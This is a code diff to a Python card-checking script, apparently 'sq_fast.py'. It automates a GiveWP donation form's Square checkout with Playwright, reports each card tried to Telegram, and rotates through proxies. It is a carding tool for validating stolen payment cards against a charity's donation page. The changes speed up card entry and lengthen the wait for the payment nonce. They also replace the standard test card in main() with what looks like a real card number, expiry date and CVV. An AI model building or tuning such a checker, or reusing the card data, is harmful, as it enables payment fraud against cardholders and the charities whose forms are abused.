@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v6.1 — select_option state + screenshot on fail
+#  sq_fast.py — v6.2 — fast fill + long nonce wait
 # ============================================================
 
 import re, time, json, sys, asyncio
@@ -238,7 +238,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v6.1\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v6.2\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -320,7 +320,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             t0 = time.time()
             give_frame = await _wait_frame(page, "givewp-route=donation-form-view", 10)
             if not give_frame:
-                log("iframe not found — reloading once")
                 try:
                     await page.reload(wait_until="domcontentloaded", timeout=45_000)
                 except Exception as e:
@@ -412,7 +411,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 await give_frame.wait_for_function(STEP3_COND, timeout=15_000, polling=150)
                 step3_ok = True
             except Exception:
-                log("step3 not reached — retrying continue")
                 try:
                     for sel, val in [('input[name="firstName"]', first_name),
                                      ('input[name="lastName"]', last_name),
@@ -434,7 +432,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # address — country + wait state options
+            # address
             t0 = time.time()
             try:
                 await give_frame.select_option('select[name="country"]', "US", timeout=5000)
@@ -453,7 +451,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                              ('input[name="zip"]', zip_code)]:
                 await _fill_fast(give_frame, sel, val)
 
-            # ★ STATE — select_option (NOT evaluate!)
+            # state — select_option
             state_selected = False
             for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
                 try:
@@ -467,16 +465,6 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                     log(f"state select err ({sel}): {str(e)[:80]}")
             if not state_selected:
                 log("⚠ state could not be selected")
-
-            # verify state in DOM
-            try:
-                state_val = await give_frame.evaluate("""() => {
-                    const s = document.querySelector('select[name="state"]');
-                    return s ? s.value : null;
-                }""")
-                log(f"state value in DOM: {state_val}")
-            except Exception:
-                pass
 
             # square radio
             try:
@@ -497,44 +485,38 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill
+            # card fill — FAST (locator.type with small delay)
             t0 = time.time()
 
-            async def type_card(selectors, value, delay=60):
+            async def type_card(selectors, value, delay=15):
                 for sel in selectors:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.click()
-                            await card_frame.wait_for_timeout(100)
-                            await page.keyboard.press("Control+A")
-                            await page.keyboard.press("Delete")
-                            await page.keyboard.type(value, delay=delay)
+                            await loc.fill("")
+                            await loc.type(value, delay=delay)
                             await page.keyboard.press("Tab")
                             return True
-                    except Exception: continue
+                    except Exception as e:
+                        log(f"type_card {sel}: {str(e)[:60]}")
+                        continue
                 return False
 
             ok1 = await type_card(['#cardNumber', 'input[name="cardNumber"]'], cn)
             ok2 = await type_card(['#expirationDate', 'input[name="expirationDate"]'], exp_str)
             ok3 = await type_card(['#cvv', 'input[name="cvv"]'], cv)
-            log(f"card fill: number={ok1} exp={ok2} cvv={ok3}")
-
-            for sel in ['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
-                        'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
-                        'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]']:
-                try:
-                    loc = card_frame.locator(sel).first
-                    if await loc.count() > 0 and await loc.is_visible():
-                        await loc.click()
-                        await card_frame.wait_for_timeout(100)
-                        await page.keyboard.type(zip_code, delay=60)
-                        await page.keyboard.press("Tab")
-                        break
-                except Exception: continue
+            ok4 = await type_card(['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
+                                   'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
+                                   'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]'],
+                                  zip_code, delay=15)
+            log(f"card fill: number={ok1} exp={ok2} cvv={ok3} postal={ok4}")
             await _t("card_type", t0)
 
-            # nonce wait
+            # wait a bit for SDK to compute nonce
+            await page.wait_for_timeout(1500)
+
+            # nonce wait — 30s
             t0 = time.time()
             nonce_ok = False
             try:
@@ -543,7 +525,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                         if (inp.name && inp.name.includes('square-card-nonce') && inp.value) return true;
                     }
                     return false;
-                }""", timeout=15_000, polling=150)
+                }""", timeout=30_000, polling=200)
                 nonce_ok = True
                 val = await give_frame.evaluate("""() => {
                     for (const inp of document.querySelectorAll('input')) {
@@ -672,7 +654,7 @@ async def check_with_rotation(card_full, tg_updates=True):
 
 
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "4111111111111111|12|2027|123"
+    card = sys.argv[1] if len(sys.argv) > 1 else "4684510480735284|04|2030|897"
     res = await check_with_rotation(card, tg_updates=True)
     print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
     print("[TIMINGS]:", flush=True)
